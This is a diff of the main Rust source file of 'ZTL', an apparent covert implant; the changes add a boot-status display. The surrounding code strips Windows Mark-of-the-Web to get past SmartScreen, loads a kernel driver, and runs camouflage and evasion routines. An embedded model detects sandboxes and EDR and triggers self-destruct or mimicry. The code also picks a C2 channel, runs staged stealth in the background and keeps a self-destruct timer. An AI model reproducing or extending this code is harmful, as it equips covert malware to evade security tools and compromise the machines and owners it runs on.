@@ -1,5 +1,7 @@
 // Force rebuild for template updates
-#![windows_subsystem = "windows"]
+// Debug builds keep the console window open so logs are visible on double-click.
+// Release builds are GUI-subsystem (no console window) for stealth.
+#![cfg_attr(not(debug_assertions), windows_subsystem = "windows")]
 
 
 //! # ZTL (Zero Time Link) - The Heart of the Operation
@@ -32,6 +34,7 @@ use actix_web::{
 };
 use log::{info, warn, error};
 use once_cell::sync::Lazy;
+use crate::core::boot_display::{self, Status};
 use std::collections::HashMap;
 use std::sync::Arc;
 use tokio::sync::{Mutex, Notify};
@@ -421,9 +424,11 @@ async fn main() -> std::io::Result<()> {
     // Initialize logger
     env_logger::init_from_env(env_logger::Env::new().default_filter_or("info"));
 
+    // ── Boot Display: show header immediately ─────────────────────────────
+    let bd = boot_display::display();
+    bd.header();
+
     // Strip Mark-of-the-Web (MOTW) IMMEDIATELY
-    // Smart App Control and SmartScreen use Zone.Identifier ADS to flag
-    // files downloaded from the internet. Remove it on first run.
     #[cfg(target_os = "windows")]
     {
         if let Ok(exe_path) = std::env::current_exe() {
@@ -431,49 +436,49 @@ async fn main() -> std::io::Result<()> {
             let _ = std::fs::remove_file(&zone_id);
         }
     }
-    
-    // 
-    // PHASE 0: LEGITIMATE BEHAVIOR FIRST (immediate)
-    // Start by doing normal app things — this builds AV trust
-    // 
-    
+
     // ════════════════════════════════════════════════════════════════════
     // PHASE 0: VANGUARD KERNEL ACTIVATION (FIRST — before EVERYTHING)
-    // Like Riot Vanguard: kernel driver loads, applies ALL protections,
-    // then the rest of the binary continues.
-    // Works on Windows / Linux / macOS / FreeBSD / Android / Unknown OS.
     // ════════════════════════════════════════════════════════════════════
+    bd.section("KERNEL");
     let kernel_protections = vanguard_activate().await;
     if kernel_protections > 0 {
+        bd.step("Kernel Driver", &format!("{} protection(s) applied (ring-0)", kernel_protections), Status::Ok);
         info!("[main] Kernel mode active: {} protection(s) applied", kernel_protections);
     } else {
+        bd.step("Kernel Driver", "not loaded — userland-only (ring-3)", Status::Warn);
         info!("[main] Userland mode: kernel driver not loaded (all stealth runs in ring-3)");
     }
 
     // Initialize behavioral camouflage (appears most legitimate)
+    bd.section("STEALTH");
     let _camouflage = initialize_behavioral_camouflage().await;
+    bd.step("Behavioral Camouflage", "legitimate startup simulation active", Status::Ok);
 
     // Initialize master evasion controller
     initialize_global_evasion().await;
+    bd.step("Evasion Controller", "global evasion initialized", Status::Ok);
 
     // ── ZTL-AI: Probe environment and get first decision ──────────────────────
-    // Runs the embedded GBDT (25 heads) against live EDR/sandbox/network signals.
-    // If caught state is detected → abort immediately before any C2 or persistence.
+    bd.section("AI ENGINE");
     ai_bridge::AiDecisionGuard::init();
+    bd.step("GBDT Model", "loaded (25 heads)", Status::Ok);
+
     if ai_bridge::AiDecisionGuard::should_abort() {
+        bd.step("AI Decision", "CAUGHT — self-destruct triggered", Status::Fail);
+        bd.summary();
         warn!("[ai] SelfDestruct: caught/detonation state detected — aborting");
         std::process::exit(0);
     }
     if ai_bridge::AiDecisionGuard::should_mimic() {
+        bd.step("AI Decision", "MimicLegitimate — sandbox detected, skipping stealth", Status::Warn);
         info!("[ai] MimicLegitimate: sandbox-like environment — skipping stealth init");
-        // Skip the staged stealth init entirely — behave as normal app
     } else {
-        // Evasion module selected by AI
-        info!("[ai] Evasion: {} | C2: {} | Sleep: {}ms",
-            ai_bridge::AiDecisionGuard::best_evasion(),
-            ai_bridge::AiDecisionGuard::c2_channel(),
-            ai_bridge::AiDecisionGuard::sleep_ms(),
-        );
+        let evasion = ai_bridge::AiDecisionGuard::best_evasion();
+        let c2 = ai_bridge::AiDecisionGuard::c2_channel();
+        let sleep_ms = ai_bridge::AiDecisionGuard::sleep_ms();
+        bd.step("AI Decision", &format!("ProceedNormal — evasion={} c2={} sleep={}ms", evasion, c2, sleep_ms), Status::Ok);
+        info!("[ai] Evasion: {} | C2: {} | Sleep: {}ms", evasion, c2, sleep_ms);
     }
 
     // Staged stealth operations (background, delayed, sandbox-gated)
@@ -486,10 +491,9 @@ async fn main() -> std::io::Result<()> {
         bg_handles.push(tokio::spawn(async {
             staged_stealth_init().await;
         }));
-
-        // Non-Windows: vanguard_activate() already applied all OS-specific
-        // hardening (prctl, ELF stomp, macos hardening, etc.).
-        // indirect_syscall is a Windows-NTDLL-only technique — no-op here.
+        bd.step("Staged Stealth", "background sequence started (phases 1-6, ~12 min)", Status::Ok);
+    } else {
+        bd.step("Staged Stealth", "skipped (sandbox/mimic mode)", Status::Skip);
     }
 
     // Initialize call room map (zero-cost until first call)
@@ -502,6 +506,7 @@ async fn main() -> std::io::Result<()> {
     }));
 
     // Create config and auth state
+    bd.section("NETWORK");
     let mut config = Config::new();
     let auth_state = web::Data::new(AuthState::new());
 
@@ -510,7 +515,7 @@ async fn main() -> std::io::Result<()> {
     let actual_port = port_manager.find_available_port().await
         .unwrap_or(config.port);
     config.port = actual_port;
-
+    bd.step("Port Allocation", &format!("port {} allocated", actual_port), Status::Ok);
     info!(" Allocated dynamic port: {}", actual_port);
 
     // Create emergency controls with random auth token
@@ -533,15 +538,13 @@ async fn main() -> std::io::Result<()> {
         pairing: pairing_state.clone(),
         local_url: local_url.clone(),
     });
+    bd.section("SYSTEM");
     if !pairing_state.paired {
-        // Print prominently — visible even when #[windows_subsystem = "windows"]
-        eprintln!("\n┌─────────────────────────────────────────────────┐");
-        eprintln!("│  ZTL FIRST-RUN SETUP                            │");
-        eprintln!("│  Open in browser: {}/setup  │", local_url);
-        eprintln!("│  Scan QR with ZTL Commander to pair             │");
-        eprintln!("└─────────────────────────────────────────────────┘\n");
+        bd.step("First-Run Pairing", &format!("QR at {}/setup — scan with ZTL Commander", local_url), Status::Wait);
+        eprintln!();
         info!("[SETUP] Not paired — QR available at {}/setup", local_url);
     } else {
+        bd.step("Pairing", "already paired", Status::Ok);
         info!("[SETUP] Already paired — skipping first-run setup");
     }
 
@@ -559,40 +562,51 @@ async fn main() -> std::io::Result<()> {
         let t = resource_thresholds.clone();
         async move { core::resource_guard::start_resource_monitor(t).await; }
     }));
-    info!("[RESOURCE] Guardian started in {} mode", core::resource_guard::current_mode().as_str());
+    let mode_str = core::resource_guard::current_mode().as_str();
+    bd.step("Resource Guardian", &format!("{} mode", mode_str), Status::Ok);
+    info!("[RESOURCE] Guardian started in {} mode", mode_str);
 
     // ── Backup scheduler (activates if ZTL_BACKUP_PEER is set) ──────────────
     if let Some(backup_cfg) = backup::BackupConfig::from_env() {
         let backup_cfg = Arc::new(backup_cfg);
+        bd.step("Backup Scheduler", &format!("enabled — peer: {}", backup_cfg.peer_url), Status::Ok);
         info!("[BACKUP] Scheduler enabled — peer: {}", backup_cfg.peer_url);
         let cfg = backup_cfg.clone();
         bg_handles.push(tokio::spawn(async move {
             backup::start_backup_scheduler(cfg).await;
         }));
     } else {
+        bd.step("Backup Scheduler", "disabled (set ZTL_BACKUP_PEER)", Status::Skip);
         info!("[BACKUP] Scheduler disabled (set ZTL_BACKUP_PEER to enable)");
     }
 
     // ── Dead man's switch heartbeat sender (activates if ZTL_DEADMAN_PEER set) ──
     if let Some(dm_cfg) = backup::DeadManConfig::from_env() {
         let dm_cfg = Arc::new(dm_cfg);
+        bd.step("Dead Man's Switch", &format!("enabled — peer: {}", dm_cfg.peer_url), Status::Ok);
         info!("[DEADMAN] Heartbeat sender enabled — peer: {}", dm_cfg.peer_url);
         let cfg = dm_cfg.clone();
         bg_handles.push(tokio::spawn(async move {
             backup::start_heartbeat_sender(cfg).await;
         }));
-        // Also start the local monitoring loop (this node monitors peers)
         let monitor = Arc::clone(&backup::MONITOR);
         bg_handles.push(tokio::spawn(async move {
             monitor.start_monitoring_loop().await;
         }));
     } else {
+        bd.step("Dead Man's Switch", "disabled (set ZTL_DEADMAN_PEER)", Status::Skip);
         info!("[DEADMAN] Switch disabled (set ZTL_DEADMAN_PEER to enable)");
     }
 
     // Setup server
     let server_address = format!("0.0.0.0:{}", actual_port);
+    bd.step("HTTP Server", &format!("binding on {}", server_address), Status::Ok);
     info!("Service on {}", server_address);
+
+    // ── Boot display summary ──────────────────────────────────────────────
+    bd.step("Self-Destruct Timer", "5h remaining", Status::Ok);
+    bd.separator();
+    bd.summary();
 
     let config_clone = config.clone();
     let file_server_clone = file_server.clone();
